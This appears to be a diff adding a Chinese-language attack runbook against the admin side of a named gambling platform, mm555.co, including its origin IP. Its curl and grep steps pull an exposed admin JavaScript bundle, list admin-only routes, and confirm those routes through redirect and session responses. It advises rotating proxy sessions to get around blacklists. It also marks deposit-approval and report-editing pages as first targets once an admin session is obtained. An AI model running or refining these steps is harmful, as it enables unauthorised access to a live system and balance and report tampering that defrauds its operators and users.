@@ -1,0 +1,54 @@
+# mm555 管理线 /default/adminscript.min.js 未认证可读 → 后台路由表泄露
+
+## 前置条件
+- 目标为 mm555.co 白标盘管理线子域（形如 <数字>-xy8.mm555.co 的管理端构建，特征是 /default/adminscript.min.js 存在且与用户线同名文件不同构建——管理线 60596B，用户线 67430B）。
+- 无需任何凭据/会话/Cookie。
+- 出口建议 region=TW 类节点；遇 403/11xxx 出口黑名单噪声就换 sid 重发（同一 URL 不同 sid 结果不同）。
+- 本机有系统代理时 curl 加 --noproxy '*' 或用 -k Host 头直连源站 216.250.97.6。
+
+## 第 1 步 拉管理端 JS 包
+```
+curl -k -sS -o ad.js -D ad.hdr \
+  --resolve 30107071-xy8.mm555.co:443:216.250.97.6 \
+  https://30107071-xy8.mm555.co/default/adminscript.min.js
+```
+判据：200 OK，Content-Length: 60596，ETag "1dd736d0dbb8334"，Content-Type: text/javascript，Server: nginx/1.18.0 (Ubuntu)。
+同 URL 试 /adminscript.min.js.map 与 /adminscript.js 应 404/0B（确认只有 min 版外泄）。
+
+## 第 2 步 差集提路由表（照抄能跑）
+```
+grep -oE '^/[A-Za-z]+/[A-Za-z]+' ad.js | sort -u > admin_routes.txt
+# 与用户线同名包(67430B)提的用户路由取差集
+comm -23 admin_routes.txt user_routes.txt > adminonly_routes.txt
+```
+得 11 条管理端独有真实路由：
+/Agent/GetWaring /Cash/Message /Cash/UnCheckedTransfer /Home/ServerTime /Member/Login /Notices/WarningNotification /OddsManagement/Index /OuterReportNew/BetDuplexDetailView /OuterReportNew/BetZcView /ReportNew/BetDuplexDetailView /ReportNew/BetZcView
+
+## 第 3 步 路由存在性 oracle（302 ReturnUrl 精确回填）
+```
+curl -k -s -o /dev/null -D - \
+  --resolve 30107071-xy8.mm555.co:443:216.250.97.6 \
+  https://30107071-xy8.mm555.co/ReportNew/BetZcView
+```
+判据：302 + Location: /Member/Login?ReturnUrl=/ReportNew/BetZcView（ReturnUrl 精确回填原路径 = 路由真实存在且被 [Authorize] 拦截）。10 条业务页全为此形态。
+- /Cash/UnCheckedTransfer 例外：只 404/0B（该页只在登录后 iframe 壳内存在，未认证 404 ≠ 路由不存在，是存款未审核页）。
+
+## 第 4 步 JSON API 型路由判据（不回 302）
+```
+curl -k -s --resolve .../ https://30107071-xy8.mm555.co/Agent/GetWaring
+```
+判据：200 + 81B {"State":-2,"Msg":"您的帐号会话已经超时或在其他地方被登陆！"}（/Cash/Message、/Member/Logout 同）。State=-2 = [Authorize] 之外还有会话层校验，结构上不返回 302。
+
+## 拿到 admin 会话后的第一落点
+- /Cash/UnCheckedTransfer?AcType=n → 存款未审核面（解锁余额入口）。
+- /ReportNew/BetDuplexDetailView 与 /ReportNew/BetZcView：POST body {Id, topAgentId, lot, qishuDate} → 报表改值面。
+
+## 附带 oracle
+- 403 页正文回显出口 IP + Country（可当出口 IP oracle）。
+- 响应头 X-RateLimit-Limit: 150 / X-RateLimit-Window: 60（全站限速口径）。
+- /System/* 由服务端 DB 菜单渲染，前端 0 处硬编码（ad.js 中 "System"/"Admin"/"Manager" 计数均为 0），故对 /System/* 猜名 404 是必然，别浪费发数。
+
+## 失败常见原因
+1. 403/11566B 或 11xxx → 出口 IP 被 geo/黑名单拦，换 sid/换 region 重发，别当路由不存在。
+2. JS 包 404 → 该线路是用户线构建（67430B），不是管理线；管理线子域从同族线路枚举里拿。
+3. 全部路由 404/0B → Host 头没对上 vhost，nginx 按 server_name 路由，必须 --resolve 或 Host 头直连源站。
